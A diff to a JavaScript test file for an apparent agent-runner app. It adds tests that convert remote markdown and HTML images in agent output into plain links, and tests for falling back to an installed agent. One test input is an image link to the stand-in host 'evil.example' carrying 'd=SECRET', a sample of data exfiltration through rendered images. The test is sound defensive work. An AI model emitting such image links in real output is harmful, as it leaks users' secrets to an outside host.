@@ -1,7 +1,7 @@
 import assert from 'node:assert/strict';
 import test from 'node:test';
 
-import { agentLabel, agentOf, effortsOf, modelName, modelOf } from '../lib/catalog.js';
+import { agentLabel, agentOf, effortsOf, modelName, modelOf, usableAgent } from '../lib/catalog.js';
 import { visualPins } from '../lib/comparator.js';
 import { lineDiff } from '../lib/diff.js';
 import { buildInspectVarCode, parseInspectOutput } from '../lib/inspector.js';
@@ -261,4 +261,35 @@ test('project memory: output fingerprints ignore execution counts; metrics and c
   assert.deepEqual(numericMetrics(runs), ['acc', 'loss']);
   assert.deepEqual(differingKeys(runs), ['lr']);
   assert.ok(lowerIsBetter('val_loss') && !lowerIsBetter('val_acc'));
+});
+
+test('remote images in agent markdown become links; local and inline ones stay', async () => {
+  const { defangRemoteImages: d } = await import('../lib/util.js');
+  assert.equal(d('![plot](https://evil.example/x.png?d=SECRET)'), '[image: plot](https://evil.example/x.png?d=SECRET)');
+  assert.equal(d('![a](<https://e.x/a b>)'), '[image: a](<https://e.x/a b>)');
+  assert.equal(d('![a](//e.x/p.png "t")'), '[image: a](//e.x/p.png)');
+  assert.equal(d('![r][1]\n\n[1]: https://e.x/i.png'), '[image: r][1]\n\n[1]: https://e.x/i.png');
+  assert.match(d('<img src="https://e.x/?q=1">'), /^&lt;img/);
+  assert.match(d('<IMG\nsrc=https://e.x/a>'), /^&lt;IMG/);
+  for (const keep of [
+    '![local](figs/loss.png)',
+    '![d](data:image/png;base64,AAAA)',
+    '![r][loc]\n\n[loc]: figs/a.png',
+    '<img src="figs/a.png">',
+    'see https://arxiv.org/abs/1 and [link](https://x.y)'
+  ]) {
+    assert.equal(d(keep), keep);
+  }
+});
+
+test('the default agent falls back to one that is installed', () => {
+  const agents = [
+    { id: 'claude', label: 'Claude Code', available: false, models: [], default: {}, effort_label: 'Effort' },
+    { id: 'agy', label: 'Antigravity', available: true, models: [], default: {}, effort_label: 'Thinking' }
+  ];
+  assert.equal(usableAgent(agents, 'claude'), 'agy');
+  assert.equal(usableAgent(agents, 'agy'), 'agy');
+  assert.equal(usableAgent([], 'claude'), 'claude', 'before the server says what is installed');
+  agents[1].available = false;
+  assert.equal(usableAgent(agents, 'claude'), 'claude', 'neither installed: keep the setting (its error explains)');
 });
